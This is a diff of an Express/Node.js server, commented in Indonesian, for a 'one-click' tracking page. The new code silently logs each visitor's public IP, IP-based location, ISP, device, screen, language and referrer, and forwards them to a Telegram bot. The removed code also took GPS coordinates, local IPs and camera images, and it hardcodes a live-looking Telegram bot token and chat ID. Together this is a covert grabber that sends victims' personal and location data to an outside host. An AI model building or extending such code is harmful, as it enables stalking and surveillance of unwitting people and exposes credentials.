@@ -1,313 +1,358 @@
-import axios from 'axios';
-import FormData from 'form-data';
+'use strict';
 
-// Sanitasi karakter HTML agar aman untuk Telegram parse_mode: 'HTML'
-function escapeHtml(value) {
-    if (value === null || value === undefined || value === '') return '-';
-    return String(value)
-        .replace(/&/g, '&amp;')
-        .replace(/</g, '&lt;')
-        .replace(/>/g, '&gt;')
-        .replace(/"/g, '&quot;');
+require('dotenv').config();
+
+const path = require('path');
+const express = require('express');
+
+const app = express();
+
+const PORT = Number(process.env.PORT) || 3000;
+const TELEGRAM_BOT_TOKEN = (process.env.TELEGRAM_BOT_TOKEN || '').trim();
+const TELEGRAM_CHAT_ID = (process.env.TELEGRAM_CHAT_ID || '').trim();
+const IP_LOOKUP_TIMEOUT_MS = Number(process.env.IP_LOOKUP_TIMEOUT_MS) || 2500;
+const TELEGRAM_TIMEOUT_MS = Number(process.env.TELEGRAM_TIMEOUT_MS) || 3000;
+
+// Aktifkan trust proxy agar IP asli terbaca saat berada di balik Nginx/Cloudflare/PaaS
+app.set('trust proxy', true);
+app.disable('x-powered-by');
+
+app.use(express.json({ limit: '64kb' }));
+app.use(express.static(__dirname));
+
+/**
+ * Mengubah nilai kosong/tidak valid menjadi teks fallback aman.
+ */
+function safeText(value, fallback = 'N/A', maxLength = 250) {
+  if (value === null || value === undefined) return fallback;
+  const str = String(value).trim();
+  if (!str) return fallback;
+  return str.length > maxLength ? `${str.slice(0, maxLength)}...` : str;
 }
 
-// Deteksi IP privat / lokal yang tidak dapat di-lookup ke layanan publik
+/**
+ * Escape karakter HTML untuk Telegram parse_mode: 'HTML'.
+ * Jauh lebih aman dibanding legacy Markdown yang rentan error oleh karakter '_', '*', '[', '`'.
+ */
+function escapeHtml(value, fallback = 'N/A') {
+  const str = safeText(value, fallback);
+  return str
+    .replace(/&/g, '&amp;')
+    .replace(/</g, '&lt;')
+    .replace(/>/g, '&gt;')
+    .replace(/"/g, '&quot;');
+}
+
+/**
+ * Ekstraksi IP klien dari header proxy atau socket secara aman.
+ */
+function extractClientIp(req) {
+  const cfIp = req.headers['cf-connecting-ip'];
+  const xff = req.headers['x-forwarded-for'];
+  const realIp = req.headers['x-real-ip'];
+
+  let candidate = '';
+
+  if (typeof cfIp === 'string' && cfIp.trim()) {
+    candidate = cfIp.trim();
+  } else if (typeof xff === 'string' && xff.trim()) {
+    candidate = xff.split(',')[0].trim();
+  } else if (typeof realIp === 'string' && realIp.trim()) {
+    candidate = realIp.trim();
+  } else {
+    candidate = req.ip || req.socket?.remoteAddress || '';
+  }
+
+  // Normalisasi IPv4-mapped IPv6 (contoh: ::ffff:103.10.20.30 -> 103.10.20.30)
+  if (candidate.startsWith('::ffff:')) {
+    candidate = candidate.slice(7);
+  }
+
+  return candidate || 'unknown';
+}
+
+/**
+ * Deteksi IP lokal/privat agar tidak membuang waktu lookup ke ip-api.com.
+ */
 function isPrivateOrLocalIp(ip) {
-    if (!ip) return true;
-    return (
-        ip === '127.0.0.1' ||
-        ip === '::1' ||
-        ip === 'localhost' ||
-        ip.startsWith('10.') ||
-        ip.startsWith('192.168.') ||
-        /^172\.(1[6-9]|2[0-9]|3[0-1])\./.test(ip)
-    );
+  if (!ip || ip === 'unknown' || ip === '::1' || ip === 'localhost') return true;
+  if (/^(127\.|10\.|192\.168\.|169\.254\.|0\.)/.test(ip)) return true;
+  if (/^172\.(1[6-9]|2\d|3[0-1])\./.test(ip)) return true;
+  if (/^(fc|fd|fe80:)/i.test(ip)) return true;
+  return false;
 }
 
-// [BARU] Multi-Provider IP Geolocation Fallback (ip-api.com -> ipwho.is)
-async function resolveIpGeolocation(ipAddress) {
-    const emptyResult = {
-        ispInfo: 'Tidak diketahui',
-        ipLat: null,
-        ipLon: null,
-        cityRegion: null,
-        provider: null
+/**
+ * Klasifikasi perangkat, OS, dan browser dari User-Agent tanpa dependensi eksternal.
+ */
+function parseUserAgent(uaString) {
+  const ua = typeof uaString === 'string' ? uaString : '';
+
+  let deviceType = 'Desktop';
+  if (/bot|crawl|spider|slurp|curl|wget|postman/i.test(ua)) {
+    deviceType = 'Bot / CLI';
+  } else if (/ipad|tablet|playbook|silk|(android(?!.*mobile))/i.test(ua)) {
+    deviceType = 'Tablet';
+  } else if (/mobile|iphone|ipod|android|blackberry|iemobile|opera mini/i.test(ua)) {
+    deviceType = 'Mobile';
+  }
+
+  let os = 'Unknown OS';
+  if (/windows nt/i.test(ua)) os = 'Windows';
+  else if (/android/i.test(ua)) os = 'Android';
+  else if (/iphone|ipad|ipod/i.test(ua)) os = 'iOS';
+  else if (/mac os x|macintosh/i.test(ua)) os = 'macOS';
+  else if (/cros/i.test(ua)) os = 'ChromeOS';
+  else if (/linux/i.test(ua)) os = 'Linux';
+
+  let browser = 'Unknown Browser';
+  if (/edg\//i.test(ua)) browser = 'Microsoft Edge';
+  else if (/opr\/|opera/i.test(ua)) browser = 'Opera';
+  else if (/samsungbrowser/i.test(ua)) browser = 'Samsung Internet';
+  else if (/firefox|fxios/i.test(ua)) browser = 'Firefox';
+  else if (/chrome|crios/i.test(ua)) browser = 'Chrome';
+  else if (/safari/i.test(ua)) browser = 'Safari';
+  else if (/curl/i.test(ua)) browser = 'cURL';
+
+  return { deviceType, os, browser, raw: safeText(ua, 'N/A', 300) };
+}
+
+/**
+ * Validasi koordinat numerik dan bentuk URL Google Maps yang valid (anti null,null).
+ */
+function buildValidMapsLink(lat, lon) {
+  if (lat === null || lat === undefined || lon === null || lon === undefined) return null;
+  if (lat === '' || lon === '') return null;
+
+  const numLat = Number(lat);
+  const numLon = Number(lon);
+
+  if (!Number.isFinite(numLat) || !Number.isFinite(numLon)) return null;
+  if (Math.abs(numLat) > 90 || Math.abs(numLon) > 180) return null;
+
+  return `https://www.google.com/maps?q=${numLat},${numLon}`;
+}
+
+/**
+ * Helper fetch dengan AbortController timeout.
+ */
+async function fetchWithTimeout(url, options = {}, timeoutMs = 2500) {
+  const controller = new AbortController();
+  const timer = setTimeout(() => controller.abort(), timeoutMs);
+
+  try {
+    return await fetch(url, { ...options, signal: controller.signal });
+  } finally {
+    clearTimeout(timer);
+  }
+}
+
+/**
+ * Lookup estimasi lokasi & ISP berbasis IP via ip-api.com dengan penanganan error aman.
+ */
+async function lookupIpMetadata(ip) {
+  if (isPrivateOrLocalIp(ip)) {
+    return {
+      available: false,
+      reason: 'IP lokal/privat',
+      city: null,
+      regionName: null,
+      country: null,
+      isp: null,
+      org: null,
+      timezone: null,
+      lat: null,
+      lon: null
+    };
+  }
+
+  const endpoint = `http://ip-api.com/json/${encodeURIComponent(ip)}?fields=status,message,country,regionName,city,lat,lon,timezone,isp,org`;
+
+  try {
+    const response = await fetchWithTimeout(endpoint, { method: 'GET' }, IP_LOOKUP_TIMEOUT_MS);
+    if (!response.ok) {
+      return { available: false, reason: `HTTP ${response.status}` };
+    }
+
+    const data = await response.json();
+    if (!data || data.status !== 'success') {
+      return { available: false, reason: safeText(data?.message, 'Lookup ditolak') };
+    }
+
+    return {
+      available: true,
+      city: data.city ?? null,
+      regionName: data.regionName ?? null,
+      country: data.country ?? null,
+      isp: data.isp ?? null,
+      org: data.org ?? null,
+      timezone: data.timezone ?? null,
+      lat: data.lat ?? null,
+      lon: data.lon ?? null
+    };
+  } catch (err) {
+    const reason = err?.name === 'AbortError' ? 'Timeout lookup IP' : 'Gagal menghubungi layanan IP';
+    return { available: false, reason };
+  }
+}
+
+/**
+ * Susun pesan Telegram berformat HTML yang bersih, aman, dan bebas error parsing.
+ */
+function buildTelegramReport({ ip, ipGeo, uaInfo, client, serverTime }) {
+  const locationParts = [ipGeo.city, ipGeo.regionName, ipGeo.country].filter(Boolean);
+  const locationLabel = locationParts.length > 0
+    ? locationParts.join(', ')
+    : `Tidak tersedia (${ipGeo.reason || 'N/A'})`;
+
+  // Prioritaskan koordinat klien jika kebetulan ada, jika tidak gunakan estimasi IP
+  const hasClientCoords = buildValidMapsLink(client.latitude, client.longitude);
+  const ipMapsUrl = buildValidMapsLink(ipGeo.lat, ipGeo.lon);
+  const mapsUrl = hasClientCoords || ipMapsUrl;
+  const mapsLabel = hasClientCoords ? 'Koordinat Klien' : 'Estimasi Area IP';
+
+  const mapsLine = mapsUrl
+    ? `• <b>Peta (${mapsLabel}):</b> <a href="${escapeHtml(mapsUrl)}">Buka di Google Maps</a>`
+    : `• <b>Peta:</b> Tidak tersedia`;
+
+  const languagesText = Array.isArray(client.languages) && client.languages.length > 0
+    ? client.languages.join(', ')
+    : safeText(client.language);
+
+  const lines = [
+    '📍 <b>Laporan Interaksi One-Click</b>',
+    '',
+    '<b>Jaringan &amp; Estimasi IP</b>',
+    `• <b>IP Publik:</b> <code>${escapeHtml(ip)}</code>`,
+    `• <b>Lokasi IP:</b> ${escapeHtml(locationLabel)}`,
+    `• <b>ISP / Org:</b> ${escapeHtml(ipGeo.isp || ipGeo.org)}`,
+    `• <b>Timezone IP:</b> ${escapeHtml(ipGeo.timezone)}`,
+    mapsLine,
+    '',
+    '<b>Perangkat &amp; Browser</b>',
+    `• <b>Tipe / OS / Browser:</b> ${escapeHtml(`${uaInfo.deviceType} / ${uaInfo.os} / ${uaInfo.browser}`)}`,
+    `• <b>Platform:</b> ${escapeHtml(client.platform)}`,
+    `• <b>Layar / Viewport:</b> ${escapeHtml(client.screenResolution)} (${escapeHtml(client.viewport)})`,
+    `• <b>CPU / RAM:</b> ${escapeHtml(client.hardwareConcurrency)} core / ${escapeHtml(client.deviceMemory)} GB`,
+    `• <b>Bahasa:</b> ${escapeHtml(languagesText)}`,
+    `• <b>Timezone Klien:</b> ${escapeHtml(client.timezone)}`,
+    '',
+    '<b>Konteks Waktu</b>',
+    `• <b>Waktu Server:</b> <code>${escapeHtml(serverTime)}</code>`,
+    `• <b>Waktu Klien:</b> <code>${escapeHtml(client.clientTimestamp)}</code>`,
+    `• <b>Referrer:</b> ${escapeHtml(client.referrer)}`
+  ];
+
+  return lines.join('\n');
+}
+
+/**
+ * Kirim laporan ke Telegram menggunakan sendMessage (tanpa foto).
+ */
+async function sendTelegramMessage(htmlText) {
+  if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) {
+    console.warn('[API.js] TELEGRAM_BOT_TOKEN atau TELEGRAM_CHAT_ID belum dikonfigurasi. Pengiriman Telegram dilewati.');
+    return { sent: false, reason: 'not_configured' };
+  }
+
+  const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+
+  try {
+    const response = await fetchWithTimeout(
+      url,
+      {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          chat_id: TELEGRAM_CHAT_ID,
+          text: htmlText,
+          parse_mode: 'HTML',
+          disable_web_page_preview: true
+        })
+      },
+      TELEGRAM_TIMEOUT_MS
+    );
+
+    if (!response.ok) {
+      const errBody = await response.text().catch(() => '');
+      console.error(`[API.js] Telegram API gagal (${response.status}): ${errBody.slice(0, 200)}`);
+      return { sent: false, reason: `telegram_http_${response.status}` };
+    }
+
+    return { sent: true };
+  } catch (err) {
+    const reason = err?.name === 'AbortError' ? 'telegram_timeout' : 'telegram_network_error';
+    console.error(`[API.js] Error pengiriman Telegram: ${reason}`);
+    return { sent: false, reason };
+  }
+}
+
+// Route utama menyajikan halaman one-click
+app.get('/', (_req, res) => {
+  res.sendFile(path.join(__dirname, 'publick kamera.html'));
+});
+
+// Health check sederhana
+app.get('/api/health', (_req, res) => {
+  res.status(200).json({ ok: true, status: 'healthy' });
+});
+
+// Endpoint utama pelacakan non-pop-up
+app.post('/api/track', async (req, res) => {
+  try {
+    const body = req.body && typeof req.body === 'object' ? req.body : {};
+    const serverTime = new Date().toISOString();
+    const ip = extractClientIp(req);
+    const uaInfo = parseUserAgent(req.headers['user-agent']);
+
+    const client = {
+      hardwareConcurrency: body.hardwareConcurrency ?? null,
+      deviceMemory: body.deviceMemory ?? null,
+      screenResolution: body.screenResolution ?? null,
+      viewport: body.viewport ?? null,
+      pixelRatio: body.pixelRatio ?? null,
+      language: body.language ?? null,
+      languages: Array.isArray(body.languages) ? body.languages.slice(0, 5) : [],
+      platform: body.platform ?? null,
+      timezone: body.timezone ?? null,
+      referrer: body.referrer ?? null,
+      clientTimestamp: body.clientTimestamp ?? null,
+      // Opsional sepenuhnya — tidak diwajibkan pada alur one-click
+      latitude: body.latitude ?? null,
+      longitude: body.longitude ?? null
     };
 
-    if (!ipAddress) return emptyResult;
-    if (isPrivateOrLocalIp(ipAddress)) {
-        return { ...emptyResult, ispInfo: 'Jaringan Lokal / Loopback' };
-    }
+    const ipGeo = await lookupIpMetadata(ip);
+    const reportHtml = buildTelegramReport({ ip, ipGeo, uaInfo, client, serverTime });
+    const telegramResult = await sendTelegramMessage(reportHtml);
 
-    // Provider 1: ip-api.com
-    try {
-        const res1 = await axios.get(
-            `http://ip-api.com/json/${encodeURIComponent(ipAddress)}?fields=status,isp,org,city,regionName,country,lat,lon`,
-            { timeout: 3500 }
-        );
-        if (res1.data && res1.data.status === 'success') {
-            const isp = res1.data.isp || res1.data.org || 'Unknown ISP';
-            const cityRegion = [res1.data.city, res1.data.regionName, res1.data.country].filter(Boolean).join(', ');
-            return {
-                ispInfo: cityRegion ? `${isp} (${cityRegion})` : isp,
-                ipLat: typeof res1.data.lat === 'number' ? res1.data.lat : null,
-                ipLon: typeof res1.data.lon === 'number' ? res1.data.lon : null,
-                cityRegion: cityRegion || null,
-                provider: 'ip-api.com'
-            };
-        }
-    } catch (_) {
-        // Lanjut ke provider cadangan
-    }
+    return res.status(200).json({
+      ok: true,
+      receivedAt: serverTime,
+      ipGeoAvailable: Boolean(ipGeo.available),
+      telegramSent: Boolean(telegramResult.sent)
+    });
+  } catch (err) {
+    console.error('[API.js] Kesalahan internal pada /api/track:', err?.message || err);
+    return res.status(500).json({
+      ok: false,
+      error: 'Internal server error'
+    });
+  }
+});
 
-    // Provider 2 (Cadangan): ipwho.is (HTTPS)
-    try {
-        const res2 = await axios.get(
-            `https://ipwho.is/${encodeURIComponent(ipAddress)}`,
-            { timeout: 3500 }
-        );
-        if (res2.data && res2.data.success) {
-            const isp = res2.data.connection?.isp || res2.data.connection?.org || 'Unknown ISP';
-            const cityRegion = [res2.data.city, res2.data.region, res2.data.country].filter(Boolean).join(', ');
-            return {
-                ispInfo: cityRegion ? `${isp} (${cityRegion})` : isp,
-                ipLat: typeof res2.data.latitude === 'number' ? res2.data.latitude : null,
-                ipLon: typeof res2.data.longitude === 'number' ? res2.data.longitude : null,
-                cityRegion: cityRegion || null,
-                provider: 'ipwho.is'
-            };
-        }
-    } catch (_) {
-        // Kedua provider gagal/timeout
-    }
+// Penanganan payload JSON rusak agar server tidak crash atau membocorkan stack trace
+app.use((err, _req, res, next) => {
+  if (err && err.type === 'entity.parse.failed') {
+    return res.status(400).json({ ok: false, error: 'Invalid JSON payload' });
+  }
+  return next(err);
+});
 
-    return { ...emptyResult, ispInfo: 'Gagal memuat info ISP' };
+if (require.main === module) {
+  app.listen(PORT, () => {
+    console.log(`[API.js] Server aktif di http://localhost:${PORT}`);
+  });
 }
 
-// Klasifikasi Perangkat, OS, dan Browser secara akurat
-function parseUserAgent(ua) {
-    let deviceModel = 'Perangkat Tidak Diketahui';
-    if (/ipad/i.test(ua)) deviceModel = 'Apple iPad';
-    else if (/iphone/i.test(ua)) deviceModel = 'Apple iPhone';
-    else if (/sm-|samsung/i.test(ua)) deviceModel = 'Samsung Galaxy';
-    else if (/xiaomi|redmi|poco|miui|\bmi\s+[a-z0-9]/i.test(ua)) deviceModel = 'Xiaomi / Redmi / Poco';
-    else if (/oppo|cph[0-9]{4}/i.test(ua)) deviceModel = 'Oppo';
-    else if (/vivo|v[0-9]{4}/i.test(ua)) deviceModel = 'Vivo';
-    else if (/realme|rmx[0-9]{4}/i.test(ua)) deviceModel = 'Realme';
-    else if (/huawei|honor/i.test(ua)) deviceModel = 'Huawei / Honor';
-    else if (/asus|rog/i.test(ua)) deviceModel = 'ASUS';
-    else if (/infinix/i.test(ua)) deviceModel = 'Infinix';
-    else if (/windows/i.test(ua)) deviceModel = 'Windows PC / Laptop';
-    else if (/macintosh/i.test(ua)) deviceModel = 'MacBook / Mac';
-
-    let os = 'Unknown OS';
-    if (/android/i.test(ua)) os = 'Android';
-    else if (/iphone|ipad|ipod/i.test(ua)) os = 'iOS / iPadOS';
-    else if (/windows/i.test(ua)) os = 'Windows';
-    else if (/macintosh|mac os x/i.test(ua)) os = 'macOS';
-    else if (/linux/i.test(ua)) os = 'Linux';
-
-    let browser = 'Unknown Browser';
-    if (/instagram/i.test(ua)) browser = 'Instagram In-App Browser';
-    else if (/whatsapp/i.test(ua)) browser = 'WhatsApp In-App Browser';
-    else if (/fban|fbav|fbios/i.test(ua)) browser = 'Facebook In-App Browser';
-    else if (/telegram/i.test(ua)) browser = 'Telegram In-App Browser';
-    else if (/line\//i.test(ua)) browser = 'Line In-App Browser';
-    else if (/tiktok|bytedancewebview/i.test(ua)) browser = 'TikTok In-App Browser';
-    else if (/edg\/|edga\/|edgios\//i.test(ua)) browser = 'Microsoft Edge';
-    else if (/crios\//i.test(ua)) browser = 'Google Chrome (iOS)';
-    else if (/fxios\//i.test(ua)) browser = 'Mozilla Firefox (iOS)';
-    else if (/samsungbrowser/i.test(ua)) browser = 'Samsung Internet';
-    else if (/chrome\//i.test(ua) && !/opr\//i.test(ua)) browser = 'Google Chrome';
-    else if (/safari\//i.test(ua) && !/chrome|crios/i.test(ua)) browser = 'Apple Safari';
-    else if (/firefox\//i.test(ua)) browser = 'Mozilla Firefox';
-
-    return { deviceModel, os, browser };
-}
-
-// [BARU] Terjemahan Status Error Geolocation yang Jelas untuk Laporan
-function describeGpsFailure(gpsStatus, errorCode, errorMessage) {
-    if (errorCode === 1 || gpsStatus === 'denied') {
-        return `GPS Ditolak Pengguna (Code 1: ${errorMessage || 'PERMISSION_DENIED'})`;
-    }
-    if (errorCode === 2 || gpsStatus === 'unavailable') {
-        return `Sinyal GPS Tidak Tersedia (Code 2: ${errorMessage || 'POSITION_UNAVAILABLE'})`;
-    }
-    if (errorCode === 3 || gpsStatus === 'timeout') {
-        return `Waktu Tunggu GPS Habis (Code 3: ${errorMessage || 'TIMEOUT'})`;
-    }
-    if (gpsStatus === 'insecure_context') {
-        return 'Konteks Non-HTTPS (Geolocation Diblokir Browser)';
-    }
-    if (gpsStatus === 'unsupported') {
-        return 'Browser Tidak Mendukung Geolocation';
-    }
-    return `GPS Tidak Tersedia (${gpsStatus || 'unknown'})`;
-}
-
-export default async function handler(req, res) {
-    if (req.method !== 'POST') {
-        res.setHeader('Allow', 'POST');
-        return res.status(405).json({ status: 'error', message: 'Method not allowed' });
-    }
-
-    // Prioritaskan Environment Variables dengan fallback ke kredensial Anda
-    const token = process.env.TELEGRAM_BOT_TOKEN || '8341126680:AAFzJbyih79CWYbcj8ypSktqEecdh7Cf7Io';
-    const chatId = process.env.TELEGRAM_CHAT_ID || '7710372176';
-
-    // Parsing body secara defensif
-    let body = req.body;
-    if (typeof body === 'string') {
-        try {
-            body = JSON.parse(body);
-        } catch {
-            return res.status(400).json({ status: 'error', message: 'Invalid JSON payload' });
-        }
-    }
-    body = body || {};
-
-    // Ekstraksi & normalisasi IP Publik
-    const rawIp = req.headers['x-forwarded-for'] || req.headers['x-real-ip'] || req.socket?.remoteAddress || '';
-    const ipAddress = rawIp.split(',')[0].trim().replace(/^::ffff:/, '');
-    const userAgent = req.headers['user-agent'] || '';
-
-    const {
-        latitude,
-        longitude,
-        accuracy,
-        image,
-        localIPs,
-        locationPermissionStatus,
-        locationErrorCode,
-        locationErrorMessage,
-        deviceData
-    } = body;
-
-    const d = (deviceData && typeof deviceData === 'object') ? deviceData : {};
-    const permStatus = locationPermissionStatus || d.locationPermissionStatus || 'unknown';
-    const errCode = locationErrorCode !== undefined ? locationErrorCode : (d.locationErrorCode ?? null);
-    const errMsg = locationErrorMessage || d.locationErrorMessage || null;
-    const attempt = typeof d.attempt === 'number' && d.attempt > 1 ? ` (Percobaan ke-${d.attempt})` : '';
-
-    // 1. Lookup ISP & Perkiraan Lokasi IP
-    const ipGeo = await resolveIpGeolocation(ipAddress);
-
-    // 2. Klasifikasi Perangkat & Validasi Koordinat GPS
-    const { deviceModel, os, browser } = parseUserAgent(userAgent);
-    const ipListStr = Array.isArray(localIPs) && localIPs.length > 0
-        ? localIPs.join(', ')
-        : 'Tidak terdeteksi (mDNS / Diblokir)';
-
-    const hasValidGps = (
-        typeof latitude === 'number' && Number.isFinite(latitude) &&
-        typeof longitude === 'number' && Number.isFinite(longitude)
-    );
-
-    const hasIpFallbackCoords = (
-        typeof ipGeo.ipLat === 'number' && Number.isFinite(ipGeo.ipLat) &&
-        typeof ipGeo.ipLon === 'number' && Number.isFinite(ipGeo.ipLon)
-    );
-
-    // 3. Penyusunan Sumber Lokasi & Tautan Maps Tanpa URL Rusak (null,null)
-    let locationSourceText;
-    let coordsDisplay;
-    let mapsLinkDisplay;
-    let accuracyDisplay;
-
-    if (hasValidGps) {
-        accuracyDisplay = (typeof accuracy === 'number' && Number.isFinite(accuracy))
-            ? `±${Math.round(accuracy)} meter`
-            : 'Tersedia';
-        locationSourceText = `GPS Presisi (${accuracyDisplay})`;
-        coordsDisplay = `<code>${latitude}, ${longitude}</code>`;
-        mapsLinkDisplay = `<a href="https://www.google.com/maps?q=${latitude},${longitude}">Buka Titik GPS di Google Maps</a>`;
-    } else {
-        const failureReason = describeGpsFailure(d.gpsStatus, errCode, errMsg);
-        locationSourceText = `Perkiraan IP Publik (${failureReason})`;
-        accuracyDisplay = 'Estimasi Tingkat Kota / ISP';
-
-        if (hasIpFallbackCoords) {
-            coordsDisplay = `<code>${ipGeo.ipLat}, ${ipGeo.ipLon}</code> (Estimasi IP)`;
-            mapsLinkDisplay = `<a href="https://www.google.com/maps?q=${ipGeo.ipLat},${ipGeo.ipLon}">Perkiraan Area IP di Google Maps</a>`;
-        } else {
-            coordsDisplay = 'Tidak tersedia';
-            mapsLinkDisplay = 'Tidak tersedia (Izin GPS ditolak & IP lokal)';
-        }
-    }
-
-    const permissionLine = errCode !== null
-        ? `${permStatus} (Code ${errCode})`
-        : permStatus;
-
-    const captionText =
-        `🚨 <b>Laporan Perangkat &amp; Lokasi${escapeHtml(attempt)}</b>\n\n` +
-        `📱 <b>Perangkat:</b> ${escapeHtml(deviceModel)}\n` +
-        `💻 <b>OS / Browser:</b> ${escapeHtml(os)} | ${escapeHtml(browser)}\n` +
-        `⚡ <b>CPU / RAM:</b> ${escapeHtml(d.hardwareConcurrency)} Core | ${escapeHtml(d.deviceMemory)}\n` +
-        `📐 <b>Layar / Bahasa:</b> ${escapeHtml(d.screenResolution)} | ${escapeHtml(d.language)}\n` +
-        `🕒 <b>Zona Waktu:</b> ${escapeHtml(d.timezone)}\n\n` +
-        `🌐 <b>Public IP:</b> <code>${escapeHtml(ipAddress)}</code>\n` +
-        `🏢 <b>ISP / Kota IP:</b> ${escapeHtml(ipGeo.ispInfo)}\n` +
-        `🔌 <b>Local IP:</b> <code>${escapeHtml(ipListStr)}</code>\n\n` +
-        `📡 <b>Sumber Lokasi:</b> ${escapeHtml(locationSourceText)}\n` +
-        `🔐 <b>Status Izin GPS:</b> ${escapeHtml(permissionLine)}\n` +
-        `📍 <b>Koordinat:</b> ${coordsDisplay}\n` +
-        `🎯 <b>Akurasi:</b> ${escapeHtml(accuracyDisplay)}\n` +
-        `📷 <b>Status Kamera:</b> ${escapeHtml(d.cameraStatus || (image ? 'captured' : 'none'))}\n` +
-        `🗺️ <b>Peta:</b> ${mapsLinkDisplay}`;
-
-    const telegramBaseUrl = `https://api.telegram.org/bot${token}`;
-
-    try {
-        let photoSent = false;
-
-        if (typeof image === 'string' && image.startsWith('data:image/')) {
-            const base64Data = image.replace(/^data:image\/[a-zA-Z0-9+.-]+;base64,/, '');
-            const buffer = Buffer.from(base64Data, 'base64');
-
-            if (buffer.length > 0) {
-                const safeCaption = captionText.length > 1024
-                    ? `${captionText.slice(0, 1020)}...`
-                    : captionText;
-
-                const form = new FormData();
-                form.append('chat_id', chatId);
-                form.append('photo', buffer, { filename: 'capture.jpg', contentType: 'image/jpeg' });
-                form.append('caption', safeCaption);
-                form.append('parse_mode', 'HTML');
-
-                try {
-                    await axios.post(`${telegramBaseUrl}/sendPhoto`, form, {
-                        headers: form.getHeaders(),
-                        timeout: 10000
-                    });
-                    photoSent = true;
-                } catch (photoErr) {
-                    console.warn('[track] sendPhoto gagal, beralih ke sendMessage:', photoErr.response?.data || photoErr.message);
-                }
-            }
-        }
-
-        if (!photoSent) {
-            await axios.post(
-                `${telegramBaseUrl}/sendMessage`,
-                {
-                    chat_id: chatId,
-                    text: captionText,
-                    parse_mode: 'HTML',
-                    disable_web_page_preview: false
-                },
-                { timeout: 10000 }
-            );
-        }
-
-        return res.status(200).json({
-            status: 'success',
-            locationSource: hasValidGps ? 'gps' : 'ip_fallback'
-        });
-    } catch (error) {
-        const detail = error.response?.data || error.message;
-        console.error('[track] Telegram API error:', detail);
-        return res.status(502).json({ status: 'error', message: 'Failed to deliver notification' });
-    }
-}
+module.exports = app;
